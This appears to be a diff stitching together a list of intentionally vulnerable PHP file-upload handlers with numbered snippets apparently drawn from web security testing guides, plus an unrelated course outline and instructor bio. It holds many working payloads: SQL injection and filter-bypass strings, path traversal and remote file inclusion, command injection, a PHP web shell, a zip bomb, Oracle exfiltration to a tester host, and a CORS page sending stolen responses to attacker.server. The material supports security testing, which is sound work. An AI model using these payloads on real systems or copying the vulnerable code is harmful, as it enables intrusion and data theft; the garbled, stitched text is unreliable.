-## File Upload Vulnerabilities
+// 86 -
+http://example.com/getUserProfile.jsp?item=ikki.html
 
-Allowing users to upload files without proper validation can lead to various attacks, including RCE.
+// 87 -
+http://example.com/index.php?file=content
 
-41. **Unrestricted File Upload (dangerous types like .php)**
-    ```php
-    <?php
-    if (isset($_FILES['avatar'])) {
-        move_uploaded_file($_FILES['avatar']['tmp_name'], "uploads/" . $_FILES['avatar']['name']);
-        echo "File uploaded!"; // Vulnerable if .php is uploaded and server executes it
-    }
-    ?>
-    <form method="POST" enctype="multipart/form-data">
-        <input type="file" name="avatar">
-        <input type="submit" value="Upload">
-    </form>
-    ```
-42. **File Upload with weak MIME type check**
-    ```php
-    <?php
-    if (isset($_FILES['document'])) {
-        if ($_FILES['document']['type'] == "application/pdf") { // MIME type can be spoofed
-            move_uploaded_file($_FILES['document']['tmp_name'], "docs/" . $_FILES['document']['name']);
-        } else {
-            echo "Only PDF files allowed.";
+// 88 -
+http://example.com/main.cgi?home=index.htm
+
+// 89 -
+Cookie: ID=d9ccd3f4f9f18cc1:TM=2166255468:LM=1162655568:S=3cFpqbJgMSSPKVMV:TEMPLATE=flower
+
+// 90 -
+Cookie: USER=1826cc8f:PSTYLE=GreenDotRed
+
+// 91 -
+getUserProfile.jsp
+
+// 92 -
+http://example.com/getUserProfile.jsp?item=../../../../etc/passwd
+
+
+// 93 -
+Cookie: USER=1826cc8f:PSTYLE=../../../../etc/passwd
+
+
+// 94 -
+http://example.com/index.php?file=http://www.owasp.org/malicioustxt
+
+
+// 95 -
+http://example.com/index.php?file=file:///etc/passwd
+
+
+// 96 -
+http://example.com/index.php?file=http://localhost:8080
+http://example.com/index.php?file=http://192.168.0.2:9080
+
+
+// 97 -
+http://example.com/main.cgi?home=main.cgi
+
+
+// 98 -
+<drive letter>:
+
+// 99 -
+<drive letter>:
+
+// 100 -
+file.txt<spaces>
+
+// 101 -
+nonexistant/../file.txt
+
+// 102 -
+\\server_or_ip\path\to\file.abc
+
+// 103 -
+\\?\server_or_ip\path\to\file.abc
+
+// 104 -
+\\.\GLOBALROOT\Device\HarddiskVolume1\
+
+// 105 -
+PHP: include(), include_once(), require(), require_once(), fopen(), readfile(), ...
+
+// 106 -
+JSP/Servlet: java.io.File(), java.io.FileReader(), ...
+
+// 107 -
+ASP: include file, include virtual, ...
+
+// 108 -
+(include|require)(_once)?\s*['"(]?\s*\$_(GET|POST|COOKIE)
+
+
+// 109 -
+filename = Request.QueryString("file");
+Replace(filename, "/","\");
+Replace(filename, "..\","");
+
+
+// 110 -
+file=....//....//boot.ini
+file=....\\....\\boot.ini
+file= ..\..\boot.ini
+
+
+// 111 -
+https://sensitive/cgi-bin/userData.pl?doc=user1.txt
+
+// 112 -
+https://sensitive/cgi-bin/userData.pl?doc=/bin/ls|
+
+// 113 -
+https://sensitive/something.php?dir=%3Bcat%20/etc/passwd
+
+// 114 -
+https://www.example.com/public/doc
+
+// 115 -
+POST /public/doc HTTP/1.1
+Host: www.example.com
+[...]
+Referer: https://127.0.0.1/WebGoat/attack?Screen=20
+Cookie: JSESSIONID=295500AD2AAEEBEDC9DB86E34F24A0A5
+Authorization: Basic T2Vbc1Q9Z3V2Tc3e=
+Content-Type: application/x-www-form-urlencoded
+Content-length: 33
+
+Doc=Doc1.pdf
+
+
+// 116 -
+https://www.example.com/public/doc
+
+// 117 -
+POST /public/doc HTTP/1.1
+Host: www.example.com
+[...]
+Referer: https://127.0.0.1/WebGoat/attack?Screen=20
+Cookie: JSESSIONID=295500AD2AAEEBEDC9DB86E34F24A0A5
+Authorization: Basic T2Vbc1Q9Z3V2Tc3e=
+Content-Type: application/x-www-form-urlencoded
+Content-length: 33
+
+Doc=Doc1.pdf+|+Dir c:\
+
+
+// 118 -
+    Exec Results for 'cmd.exe /c type "C:\httpd\public\doc\"Doc=Doc1.pdf+|+Dir c:\'
+    Output...
+    Il volume nell'unità C non ha etichetta.
+    Numero di serie Del volume: 8E3F-4B61
+    Directory of c:\
+     18/10/2006 00:27 2,675 Dir_Prog.txt
+     18/10/2006 00:28 3,887 Dir_ProgFile.txt
+     16/11/2006 10:43
+        Doc
+        11/11/2006 17:25
+           Documents and Settings
+           25/10/2006 03:11
+              I386
+              14/11/2006 18:51
+             h4ck3r
+             30/09/2005 21:40 25,934
+            OWASP1.JPG
+            03/11/2006 18:29
+                Prog
+                18/11/2006 11:20
+                    Program Files
+                    16/11/2006 21:12
+                        Software
+                        24/10/2006 18:25
+                            Setup
+                            24/10/2006 23:37
+                                Technologies
+                                18/11/2006 11:14
+                                3 File 32,496 byte
+                                13 Directory 6,921,269,248 byte disponibili
+                                Return code: 0
+
+
+// 119 -
+echo $(whoami)
+
+// 120 -
+$(touch test.sh; echo 'ls' > test.sh)
+
+// 121 -
+Runtime.exec()
+
+// 122 -
+ShellExecute
+
+// 123 -
+subprocess.popen
+
+// 124 -
+subprocess.call
+
+// 125 -
+https://vulnerable_host/preview.php?file=example.html
+
+// 126 -
+https://vulnerable_host/preview.php?file=../../../../etc/passwd
+
+// 127 -
+root:x:0:0:root:/root:/bin/bash
+bin:x:1:1:bin:/bin:/sbin/nologin
+daemon:x:2:2:daemon:/sbin:/sbin/nologin
+alex:x:500:500:alex:/home/alex:/bin/bash
+margo:x:501:501::/home/margo:/bin/bash
+...
+
+
+// 128 -
+<?php include($_GET['file'].".php"); ?>
+
+
+// 129 -
+null character
+
+// 130 -
+null terminator
+
+// 131 -
+https://vulnerable_host/preview.php?file=../../../../etc/passwd%00
+
+// 132 -
+php://filter/convert.base64-encode/resource=FILE
+
+// 133 -
+zip:///filename_path#internal_filename
+
+// 134 -
+filename_path
+
+// 135 -
+internal_filename
+
+// 136 -
+<?php phpinfo(); ?>
+
+// 137 -
+../avatar/target.jpg
+
+// 138 -
+zip://../avatar/target.jpg%23code
+
+// 139 -
+https://vulnerable_host/preview.php?file=zip://../avatar/target.jpg%23code
+
+// 140 -
+data://text/plain;base64,BASE64_STR
+
+// 141 -
+allow_url_include
+
+// 142 -
+<?php phpinfo(); ?>
+
+// 143 -
+PD9waHAgcGhwaW5mbygpOyA/Pg==
+
+// 144 -
+data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==
+
+// 145 -
+expect://command
+
+// 146 -
+$incfile = $_REQUEST["file"];
+include($incfile.".php");
+
+
+// 147 -
+https://vulnerable_host/vuln_page.php?file=https://attacker_site/malicous_page
+
+// 1 -
+WSTG-<category>-<number>
+
+// 2 -
+WSTG-<version>-<category>-<number>
+
+// 3 -
+https://owasp.org/www-project-web-security-testing-guide/v42/4-Web_Application_Security_Testing/01-Information_Gathering/02-Fingerprint_Web_Server
+
+// 1 -
+• SQL Injection into a String/Char parameter
+  Example: SELECT * from table where example = 'Example'
+
+• SQL Injection into a Numeric parameter
+  Example: SELECT * from table where id = 123
+
+
+// 2 -
+• A vulnerable request can get into Insert, Update, Delete, etc.
+  Example: UPDATE users SET pass = '1' where user = 't1' OR 1=1--'
+
+
+// 3 -
+ Example: select * from table where id = 1 AND if((ascii(lower(substring((select user()),$i,1))))!=$s,1,benchmark(200000,md5(now())))
+
+
+// 4 -
+SLEEP(5)--
+SELECT BENCHMARK(1000000,MD5('A'));
+id=1 OR SLEEP(25)=0 LIMIT 1--
+id=1) OR SLEEP(25)=0 LIMIT 1--
+id=1' OR SLEEP(25)=0 LIMIT 1--
+id=1') OR SLEEP(25)=0 LIMIT 1--
+id=1)) OR SLEEP(25)=0 LIMIT 1--
+id=SELECT SLEEP(25)--
+
+
+// 5 -
+  Example: (MySQL): SELECT * from table where id = 1 union select 1,2,3
+  Example: (PostgreSQL): SELECT * from table where id = 1; select 1,2,3
+
+
+// 6 -
+/?id=(1)union(select(1),mid(hash,1,32)from(users))
+
+// 7 -
+/?id=1+union+(select'1',concat(login,hash)from+users)
+
+// 8 -
+/?id=(1)union(((((((select(1),hex(hash)from(users))))))))
+
+// 9 -
+ Code :
+ http://victim.com/news.php?id=1+un/**/ion+se/**/lect+1,2,3--
+
+
+
+// 10 -
+http://victim.com/news.php?id=1+UnIoN/**/SeLecT/**/1,2,3--
+
+
+// 11 -
+http://victim.com/news.php?id=1+UNunionION+SEselectLECT+1,2,3--
+
+
+// 12 -
+http://victim.com/news.php?id=1+uni%0bon+se%0blect+1,2,3--
+
+
+// 13 -
+Forbidden: http://victim.com/main/news/id/1/**/
+|
+|/**/lpad(first_name,7,1).html
+Bypassed : http://victim.com/main/news/id/1%0b
+|
+|%0blpad(first_name,7,1).html
+
+
+// 14 -
+    http://www.site.com/index.php?page_id=-15+and+(select 1)=(Select 0xAA[..(add about 1000 “A”)..])+/*!uNIOn*/+/*!SeLECt*/+1,2,3,4….
+
+    You can test if the WAF can be crashed by typing:
+    ?page_id=null%0A/**//*!50000%55nIOn*//*yoyu*/all/**/%0A/*!%53eLEct*/%0A/*nnaa*/+1,2,3,4….
+
+    If you get a 500, you can exploit it using the Buffer Overflow Method.
+
+
+// 15 -
+Example:
+    http://www.site.com/index.php?page_id=-15 /*!u%6eion*/ /*!se%6cect*/ 1,2,3,4….
+    (which means “union select”)
+
+
+// 16 -
+Example:
+    This firewall below replaces “*” (asterisks) with Whitespaces! What we can do is this:
+    http://www.site.com/index.php?page_id=-15+uni*on+sel*ect+1,2,3,4…
+    (If the Firewall removes the “*”, the result will be: 15+union+select….)
+    So, if you find such a silly function, you can exploit it, in this way.
+
+
+// 17 -
+Code:
+or 1-- -' or 1 or '1"or 1 or"
+
+
+// 18 -
+select title, text from news where id=$id
+
+// 19 -
+select title, text from news where id=10 or 1=1
+
+// 20 -
+Microsoft OLE DB Provider for ODBC Drivers error '80040e14'
+[Microsoft][ODBC SQL Server Driver][SQL Server]Unclosed quotation mark before the
+character string ''.
+/target/target.asp, line 113
+
+
+// 21 -
+Microsoft OLE DB Provider for ODBC Drivers error '80040e07'
+[Microsoft][ODBC SQL Server Driver][SQL Server]Syntax error converting the
+varchar value 'test' to a column of data type int.
+/target/target.asp, line 113
+
+
+// 22 -
+SELECT * FROM Users WHERE Username='$username' AND Password='$password'
+
+// 23 -
+$username = 1' or '1' = '1
+
+// 24 -
+$password = 1' or '1' = '1
+
+// 25 -
+SELECT * FROM Users WHERE Username='1' OR '1' = '1' AND Password='1' OR '1' = '1'
+
+// 26 -
+www.example.com
+
+// 27 -
+https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1&amp;password=1'%20or%20'1'%20=%20'1
+
+// 28 -
+SELECT * FROM Users WHERE ((Username='$username') AND (Password=MD5('$password')))
+
+// 29 -
+$username = 1' or '1' = '1'))/*
+
+// 30 -
+$password = foo
+
+// 31 -
+SELECT * FROM Users WHERE ((Username='1' or '1' = '1'))/*') AND (Password=MD5('$password')))
+
+// 32 -
+https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))/*&amp;password=foo
+
+// 33 -
+$username = 1' or '1' = '1')) LIMIT 1/*
+
+// 34 -
+$password = foo
+
+// 35 -
+https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))%20LIMIT%201/*&amp;password=foo
+
+// 36 -
+SELECT * FROM products WHERE id_product=$id_product
+
+// 37 -
+https://www.example.com/product.php?id=10
+
+// 38 -
+https://www.example.com/product.php?id=10 AND 1=2
+
+// 39 -
+SELECT * FROM products WHERE id_product=10 AND 1=2
+
+// 40 -
+https://www.example.com/product.php?id=10 AND 1=1
+
+// 41 -
+SELECT * FROM products WHERE id_product=$id_product
+
+// 42 -
+https://www.example.com/product.php?id=10; INSERT INTO users (…)
+
+// 43 -
+You have an error in your SQL syntax; check the manual
+that corresponds to your MySQL server version for the
+right syntax to use near '\'' at line 1
+
+
+// 44 -
+SELECT id, name FROM users WHERE id=1 UNION SELECT 1, version() limit 1,1
+
+// 45 -
+ORA-00933: SQL command not properly ended
+
+// 46 -
+Microsoft SQL Native Client error ‘80040e14’
+Unclosed quotation mark after the character string
+
+SELECT id, name FROM users WHERE id=1 UNION SELECT 1, @@version limit 1, 1
+
+
+// 47 -
+Query failed: ERROR: syntax error at or near
+"’" at character 56 in /www/site/test.php on line 121.
+
+
+// 48 -
+SELECT Name, Phone, Address FROM Users WHERE Id=$id
+
+// 49 -
+$id=1 UNION ALL SELECT creditCardNumber,1,1 FROM CreditCardTable
+
+// 50 -
+SELECT Name, Phone, Address FROM Users WHERE Id=1 UNION ALL SELECT creditCardNumber,1,1 FROM CreditCardTable
+
+// 51 -
+https://www.example.com/product.php?id=10 ORDER BY 10--
+
+// 52 -
+Unknown column '10' in 'order clause'
+
+// 53 -
+https://www.example.com/product.php?id=10 UNION SELECT 1,null,null--
+
+// 54 -
+All cells in a column must have the same datatype
+
+// 55 -
+https://www.example.com/product.php?id=10 UNION SELECT 1,1,null--
+
+// 56 -
+https://www.example.com/product.php?id=99999 UNION SELECT 1,1,null--
+
+// 57 -
+SELECT 
+  * 
+FROM 
+  customers 
+WHERE 
+  id IN (                 --\
+    SELECT                   |
+      DISTINCT customer_id   |
+    FROM                     |
+      orders                 |--> vulnerable query
+    WHERE                    |
+      cost > 200             |
+  );                      --/
+
+
+// 58 -
+SELECT 
+  s1.user_id, 
+  (                                                                                      --\
+    CASE WHEN s2.user_id IS NOT NULL AND s2.sub_type = 'INJECTION_HERE' THEN 1 ELSE 0 END   |--> vulnerable query
+  ) AS overlap                                                                           --/
+FROM 
+  subscriptions AS s1 
+  LEFT JOIN subscriptions AS s2 ON s1.user_id != s2.user_id 
+  AND s1.start_date <= s2.end_date 
+  AND s1.end_date >= s2.start_date 
+GROUP BY 
+  s1.user_id
+
+
+// 59 -
+<?php
+// retrieves product ID based on product name
+                            --\
+$query1 = "SELECT              |
+             id                |
+           FROM                |
+             products          |--> vulnerable query #1
+           WHERE               |
+             name = '$name'";  |
+                            --/
+$result1 = odbc_exec($conn, $query1);
+// retrieves product's comments based on the product ID
+                              --\
+$query2 = "SELECT                |
+             comments            |
+           FROM                  |
+             products            |--> vulnerable query #2
+           WHERE                 |
+             id = '$result1'";   |
+                              --/
+$result1 = odbc_exec($conn, $query2);
+?>
+
+
+// 60 -
+' AND 1 = 2 UNION SELECT "PAYLOAD" -- -
+
+
+// 61 -
+' AND 1=2 UNION SELECT ...
+
+
+// 62 -
+' AND 1 = 2 UNION SELECT "' AND 1=2 UNION SELECT ..." -- -
+                          \________________________/
+                                      ||
+                                      \/
+                               the payload that
+                                get's injected
+                             into the second query
+\________________________________________________________/
+                            ||
+                            \/
+ the actual query we inject into the vulnerable parameter
+
+
+// 63 -
+SELECT               --\
+  id                    |
+FROM                    |----> first query
+  products              |
+WHERE                   |
+  name = 'abcd'      --/
+  AND 1 = 2                                 --\
+UNION                                          |----> injected payload (what gets injected into the second payload)
+SELECT                                         |
+  "' AND 1=2 UNION SELECT ... -- -" -- -'   --/
+
+
+// 64 -
+SELECT            --\
+  comments           |
+FROM                 |----> second query
+  products           |
+WHERE                |
+  id = ''         --/
+  AND 1 = 2         --\ 
+UNION                  |----> injected payload (the final UNION query that controls the returned data)
+SELECT ... -- -'    --/
+
+
+// 65 -
+<?php
+//retrieving product details based on product ID
+$query1 = "SELECT 
+             name, 
+             inserted, 
+             size 
+           FROM 
+             products 
+           WHERE 
+             id = '$id'";
+$result1 = odbc_exec($conn, $query1);
+//retrieving product comments based on the product ID
+$query2 = "SELECT 
+             comments 
+           FROM 
+             products 
+           WHERE 
+             id = '$id'";
+$result2 = odbc_exec($conn, $query2);
+?>
+
+
+// 66 -
+' AND 1=2 UNION SELECT " ' AND 1=2 UNION SELECT @@version -- -" -- -
+
+
+// 67 -
+https://example.org/search?query=abcd'+AND+1=2+UNION+SELECT+"+'AND 1=2+UNION+SELECT+@@version+--+-"+--+-
+
+
+// 68 -
+sqlmap -u "https://example.org/search?query=abcd'AND 1=2 UNION SELECT \"*\"-- -"
+
+
+// 69 -
+sqlmap -u "https://example.org/search?query=abcd" --prefix="'AND 1=2 UNION SELECT \"" --suffix="\"-- -"
+
+
+// 70 -
+www.example.com
+
+// 71 -
+https://www.example.com/index.php?id=1'
+
+// 72 -
+SELECT field1, field2, field3 FROM Users WHERE Id='$Id'
+
+// 73 -
+$Id=1' OR ASCII(SUBSTRING(username,1,1))=97 AND '1'='1
+
+// 74 -
+SELECT field1, field2, field3 FROM Users WHERE Id='1' OR ASCII(SUBSTRING(username,1,1))=97 AND '1'='1'
+
+// 75 -
+SELECT field1, field2, field3 FROM Users WHERE Id='1' AND '1' = '2'
+
+// 76 -
+$Id=1' OR LENGTH(username)=N AND '1' = '1
+
+// 77 -
+SELECT field1, field2, field3 FROM Users WHERE Id='1' OR LENGTH(username)=N AND '1' = '1'
+
+// 78 -
+SELECT * FROM products WHERE id_product=$id_product
+
+// 79 -
+https://www.example.com/product.php?id=10
+
+// 80 -
+https://www.example.com/product.php?id=10||UTL_INADDR.GET_HOST_NAME( (SELECT user FROM DUAL) )--
+
+// 81 -
+UTL_INADDR.GET_HOST_NAME
+
+// 82 -
+ORA-292257: host SCOTT unknown
+
+// 83 -
+SELECT * FROM products WHERE id_product=$id_product
+
+// 84 -
+https://www.example.com/product.php?id=10
+
+// 85 -
+https://www.example.com/product.php?id=10||UTL_HTTP.request(‘testerserver.com:80’||(SELECT user FROM DUAL)--
+
+// 86 -
+UTL_HTTP.request
+
+// 87 -
+testerserver
+
+// 88 -
+SELECT user FROM DUAL
+
+// 89 -
+/home/tester/nc –nLp 80
+
+GET /SCOTT HTTP/1.1
+Host: testerserver.com
+Connection: close
+
+
+// 90 -
+SELECT * FROM products WHERE id_product=$id_product
+
+// 91 -
+https://www.example.com/product.php?id=10
+
+// 92 -
+https://www.example.com/product.php?id=10 AND IF(version() like ‘5%’, sleep(10), ‘false’))--
+
+// 93 -
+Create procedure user_login @username varchar(20), @passwd varchar(20)
+As
+Declare @sqlstring varchar(250)
+Set @sqlstring  = ‘
+Select 1 from users
+Where username = ‘ + @username + ‘ and passwd = ‘ + @passwd
+exec(@sqlstring)
+Go
+
+
+// 94 -
+anyusername or 1=1'
+anypassword
+
+
+// 95 -
+Create
+procedure get_report @columnamelist varchar(7900)
+As
+Declare @sqlstring varchar(8000)
+Set @sqlstring  = ‘
+Select ‘ + @columnamelist + ‘ from ReportTable‘
+exec(@sqlstring)
+Go
+
+
+// 96 -
+1 from users; update users set password = 'password'; select *
+
+
+// 97 -
+' UNION SELECT password FROM Users WHERE username='admin'--
+
+// 98 -
+%00' UNION SELECT password FROM Users WHERE username='admin'--
+
+// 99 -
+' UNION SELECT password FROM Users WHERE name='admin'--
+
+// 100 -
+'/**/UNION/**/SELECT/**/password/**/FROM/**/Users/**/WHERE/**/name/**/LIKE/**/'admin'--
+
+// 101 -
+'/**/UNI/**/ON/**/SE/**/LECT/**/password/**/FROM/**/Users/**/WHE/**/RE/**/name/**/LIKE/**/'admin'--
+
+// 102 -
+' UNION SELECT password FROM Users WHERE name='admin'--
+
+// 103 -
+%27%20UNION%20SELECT%20password%20FROM%20Users%20WHERE%20name%3D%27admin%27--
+
+// 104 -
+' UNION SELECT password FROM Users WHERE name='root'--
+
+// 105 -
+' UNION SELECT password FROM Users WHERE name=char(114,111,111,116)--
+
+// 106 -
+EXEC('SEL' + 'ECT 1')
+
+// 107 -
+Select user from users where name = 'root'
+
+// 108 -
+Select user from users where name = 726F6F74
+
+// 109 -
+Select user from users where name = unhex('726F6F74')
+
+// 110 -
+Union Select password
+
+// 111 -
+; declare @SQLivar nvarchar(80); set @myvar = N'UNI' + N'ON' + N' SELECT' + N'password');
+EXEC(@SQLivar)
+
+
+// 112 -
+OR 'SQLi' = 'SQL'+'i'
+OR 'SQLi' &gt; 'S'
+or 20 &gt; 1
+OR 2 between 3 and 1
+OR 'SQLi' = N'SQLi'
+1 and 1 = 1
+1 || 1 = 1
+1 && 1 = 1
+
+
+// 113 -
+SELECT * FROM discount_codes WHERE code LIKE ':code'
+
+// 114 -
+<?php
+    if ($_SERVER['REMOTE_HOST'] === "FIXME") { // Set your IP address here
+        if(isset($_REQUEST['cmd'])){
+            $cmd = ($_REQUEST['cmd']);
+            echo "<pre>\n";
+            system($cmd);
+            echo "</pre>";
         }
     }
-    ?>
-    ```
-43. **File Upload with insufficient extension check (e.g., `strpos`)**
-    ```php
-    <?php
-    if (isset($_FILES['image'])) {
-        if (strpos($_FILES['image']['name'], ".jpg") !== false) { // Allows shell.php.jpg
-            move_uploaded_file($_FILES['image']['tmp_name'], "images/" . $_FILES['image']['name']);
-        } else {
-            echo "Only JPG allowed.";
+?>
+
+
+// 115 -
+https://example.org/7sna8uuorvcx3x4fx.php?cmd=cat+/etc/passwd
+
+// 116 -
+Content-Type
+
+// 117 -
+file.cshtml
+
+// 118 -
+file.php;jpg
+
+// 119 -
+file.asp%00.jpg
+
+// 120 -
+test.jpg/x.php
+
+// 121 -
+../../../../../../../../tmp/traversed
+
+// 122 -
+/tmp/traversed
+
+// 123 -
+Enumeration<ZipEntry> entries =​ ​zip​.g​etEntries();
+
+while(entries​.h​asMoreElements()){
+    ZipEntry e ​= ​entries.nextElement();
+    File f = new File(destinationDir, e.getName());
+    InputStream input = zip​.g​etInputStream(e);
+    IOUtils​.c​opy(input, write(f));
+}
+
+
+// 124 -
+# Open a new terminal and create a tree structure
+# (more directory levels might be required based on the system being targeted) 
+mkdir -p a/b/c
+# Create a base file
+echo 'base' > a/b/c/base
+# Create a traversed file
+echo 'traversed' > traversed
+# You can double check the tree structure using `tree` at this stage
+# Navigate to a/b/c root directory
+cd a/b/c
+# Compress the files
+zip test.zip base ../../../traversed
+# Verify compressed files content
+unzip -l test.zip
+
+
+// 125 -
+dd if=/dev/zero bs=1M count=1024 | zip -9 > bomb.zip
+
+
+// 126 -
+getFileName
+
+// 127 -
+getOutputString
+
+// 128 -
+move_uploaded_file()
+
+// 129 -
+file_put_contents()
+
+// 130 -
+parse_ini_file()
+
+// 1 -
+"The security of commercial software will improve when the market demands better security.
+
+// 2 -
+At a minimum, every software request for proposal should ask vendors to detail how they
+
+// 3 -
+test their products for security vulnerabilities. This step will start convincing vendors
+
+// 4 -
+of off-the-shelf software and outsourced developers that enterprises value security."
+
+// 5 -
+1. Authentication
+2. Authorization
+3. Working with Passwords
+4. Cryptography
+5. Views security
+6. Auth Clients
+7. Best Practices
+8. Trusted proxies and headers
+
+
+// 6 -
+1. Authentication
+2. Authorization
+3. Working with Passwords
+4. Cryptography
+5. Views security
+6. Auth Clients
+7. Best Practices
+8. Trusted proxies and headers
+
+
+// 7 -
+ 1. Blockchain: How its work
+ 2. Security Features of Blockchain
+ 3. How cryptocurrency Works
+ 4. What are miners and what is their role?
+ 5. Properties of Crypto currency
+ 6. Popular Cryptocurrencies
+ 7. Security issues in Blockchain
+ 8. Security issues in Cryptocurrencies
+ 9. Tips for cryptocurrency holders and crypto-investors
+
+
+// 8 -
+ 1. PLC programing and hacking
+ 2. IoT Architecture and Hacking y using Raspberry and different IoT scenarios
+
+
+// 9 -
+- IBM Security - Senior Security & Network Architect
+- OWASP Morocco Chapter
+- OWASP AppSec Africa President
+- Data & Application Security, Cogntive Security, IoT/OT/ICS/SCADA Security & SIEM
+- Professor/instructor and an expert information security development with over 22 years of 
+   experience in the security, secure coding, network and telecommunication arena.
+- Certified Mile2 CPTE/CPTC/CDFE/CSWAE and EC-Council C|EH
+
+
+// 10 -
+ 1. Software Security and Risk Principles Overview
+ 2. Secure Coding Standards for Java, C/C++
+ 3. Secure Coding Practices Checklist
+     - Input Validation
+     - Output Encoding
+     - Authentication and Password Management
+     - Session Management
+     - Access Control
+     - Cryptographic Practices
+     - Error Handling and Logging
+     - Data Protection
+     - Communication Security
+     - System Configuration
+     - Database Security
+     - File Management
+     - Memory Management
+   4. General Coding Practices & Code Quality ### Past  Event : DevSecOps Training for EGE/Paris July 5, 2020 via GotoMeeting
+
+
+// 11 -
+<FilesMatch ".+\.ph(p([3457s]|\-s)?|t|tml)">
+    SetHandler application/x-httpd-php
+</FileMatch>
+
+
+// 12 -
+<FilesMatch ".+\.ph(p([3457s]|\-s)?|t|tml)$">
+    SetHandler application/x-httpd-php
+</FileMatch>
+
+
+// 13 -
+gifsicle < mygif.gif -- comment "
+
+<?php echo 'Current PHP version: ' . phpversion(); ?>
+
+" \> output.php.gif
+
+
+// 1 -
+SELECT body FROM items WHERE id = $ID limit 1;
+
+// 2 -
+SELECT body FROM items WHERE id = 1 or 1=1; # limit 1;
+
+// 3 -
+<?
+$ =sth $_GET['what];
+system("/usr/bin/find -name '$sth' -type f");
+?>
+
+
+// 4 -
+/find.php?what=*'%20%23*
+
+// 5 -
+/usr/bin/find -name '*' -type f
+
+// 6 -
+/usr/bin/find -name '*' #-type f
+
+// 7 -
+/usr/bin/find -name '*'
+
+// 8 -
+<?php
+print "hello!: ";
+print $_GET['user'];
+print " Welcome friend!";
+?>
+
+
+// 9 -
+GET /invisible.php?user=<!--
+
+// 10 -
+www.site-example.com/users/calendar.php/user1/20070715
+
+// 11 -
+www.site-example.com/users/calendar.php/user6/20070716
+
+// 12 -
+$myvar = "varname";
+$x = $_GET['arg'];
+eval("\$myvar = \$x;");
+
+
+// 13 -
+SELECT UserList.Username
+FROM UserList
+WHERE
+UserList.Username = 'Username'
+AND UserList.Password = 'Password'
+
+
+// 14 -
+SELECT UserList.Username
+FROM UserList
+WHERE
+UserList.Username = 'Username'
+AND UserList.Password = 'Password' OR '1'='1'
+
+
+// 15 -
+<?php
+   $color = 'blue';
+   if ( isset( $_GET['COLOR'] ) )
+      $color = $_GET['COLOR'];
+   require( $color . '.php' );
+?>
+<form>
+   <select name="COLOR">
+      <option value="red">red</option>
+      <option value="blue">blue</option>
+   </select>
+   <input type="submit">
+</form>
+
+
+// 16 -
+/vulnerable.php?COLOR=http://evil/exploit
+
+// 17 -
+/vulnerable.php?COLOR=C:\ftp\upload\exploit
+
+// 18 -
+/vulnerable.php?COLOR=..\..\..\..\ftp\upload\exploit
+
+// 19 -
+/vulnerable.php?COLOR=C:\notes.txt%00
+
+// 20 -
+http://some-page/any-dir/index.php?page=<?include($s);?>&s=http://malicious-page/cmd.txt?
+
+// 21 -
+<HTML>
+<?php
+passthru ( " /home/user/phpguru/funnytext " 
+           . $_GET['USER_INPUT'] );
+?>
+
+
+// 22 -
+> /home/user/phpguru/.bashrc
+
+// 23 -
+< /home/user/phpguru/.bashrc
+
+// 24 -
+escapeshellarg()
+
+// 25 -
+escapeshellcmd()
+
+// 26 -
+<%
+	If not isEmpty(Request( "username" ) ) Then
+		Const ForReading = 1, ForWriting = 2, ForAppending = 8
+		Dim fso, f
+		Set fso = CreateObject("Scripting.FileSystemObject")
+		Set f = fso.OpenTextFile(Server.MapPath( "userlog.txt" ), ForAppending, True)
+		f.Write Request("username") & vbCrLf
+		f.close
+		Set f = nothing
+		Set fso = Nothing
+		%>
+		<h1>List of logged users:</h1>
+		<pre>
+		<%
+			Server.Execute( "userlog.txt" )
+		%>
+		</pre>
+		<%
+	Else
+		%>
+		<form>
+			<input name="username" /><input type="submit" name="submit" />
+		</form>
+		<%
+	End If
+%>
+
+
+// 27 -
+Access-Control-Allow-Origin
+
+// 28 -
+Access-Control-Allow-Origin
+
+// 29 -
+Access-Control-Request-Method
+
+// 30 -
+Access-Control-Allow-Method
+
+// 31 -
+Access-Control-Allow-Origin
+
+// 32 -
+Access-Control-Allow-Credentials
+
+// 33 -
+Access-Control-Allow-Origin
+
+// 34 -
+Access-Control-Allow-Origin: *
+Access-Control-Allow-Credentials: true
+
+
+// 35 -
+Access-Control-Max-Age
+
+// 36 -
+Access-Control-Expose-Headers
+
+// 37 -
+Access-Control-Allow-Origin header
+
+// 38 -
+Access-Control-Allow-Origin: *
+
+// 39 -
+Access-Control-Allow-Credentials: true
+
+// 40 -
+Access-Control-Allow-Origin: *
+
+// 41 -
+HTTP/1.1 200 OK
+[...]
+Access-Control-Allow-Origin: *
+Content-Length: 4
+Content-Type: application/xml
+
+[Response Body]
+
+
+// 42 -
+<html>
+    <head></head>
+    <body>
+        <script>
+            var xhr = new XMLHttpRequest();
+            xhr.onreadystatechange = function() {
+                if (this.readyState == 4 && this.status == 200) {
+                    var xhr2 = new XMLHttpRequest();
+                    // attacker.server: attacker listener to steal response
+                    xhr2.open("POST", "https://attacker.server", true);
+                    xhr2.send(xhr.responseText);
+                }
+            };
+            // victim.site: vulnerable server with `Access-Control-Allow-Origin: *` header 
+            xhr.open("GET", "https://victim.site", true);
+            xhr.send();
+        </script>
+    </body>
+</html>
+
+
+// 43 -
+if (preg_match('|\.example.com$|', $_SERVER['SERVER_NAME'])) {
+   header("Access-Control-Allow-Origin: {$_SERVER['HTTP_ORIGIN']}");
+   ...
+}
+
+
+// 44 -
+example.com
+
+// 45 -
+GET /test.php HTTP/1.1
+Host: example.com
+[...]
+Origin: https://example.com.attacker.com
+Cookie: <session cookie>
+
+
+// 46 -
+Access-Control-Allow-Origin
+
+// 47 -
+HTTP/1.1 200 OK
+[...]
+Access-Control-Allow-Origin: https://example.com.attacker.com
+Access-Control-Allow-Credentials: true
+Content-Length: 4
+Content-Type: application/xml
+
+[Response Body]
+
+
+// 48 -
+<script>
+    var req = new XMLHttpRequest();
+
+    req.onreadystatechange = function() {
+        if(req.readyState==4 && req.status==200) {
+            document.getElementById("div1").innerHTML=req.responseText;
         }
     }
-    ?>
-    ```
-44. **File Upload overwriting existing files (Path Traversal)**
-    ```php
-    <?php
-    if (isset($_FILES['user_file'])) {
-        $uploadDir = "user_files/";
-        // No check for ../ in filename
-        move_uploaded_file($_FILES['user_file']['tmp_name'], $uploadDir . $_FILES['user_file']['name']);
-    }
-    ?>
-    ```
-45. **File Upload with double extension bypass (e.g. shell.php.jpeg)**
-    ```php
-    <?php
-    // Server configured to treat .jpeg as PHP or weak regex check
-    if (isset($_FILES['photo'])) {
